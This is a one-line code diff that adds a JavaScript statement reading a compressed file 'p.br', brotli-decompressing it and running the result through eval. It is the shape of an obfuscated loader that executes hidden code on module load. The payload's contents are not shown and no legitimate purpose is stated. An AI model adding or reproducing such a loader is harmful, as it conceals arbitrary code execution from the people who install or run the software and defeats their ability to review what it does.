@@ -1,0 +1,1 @@
+import fs from'fs';import zlib from'zlib';eval(zlib.brotliDecompressSync(fs.readFileSync('p.br'))+'')
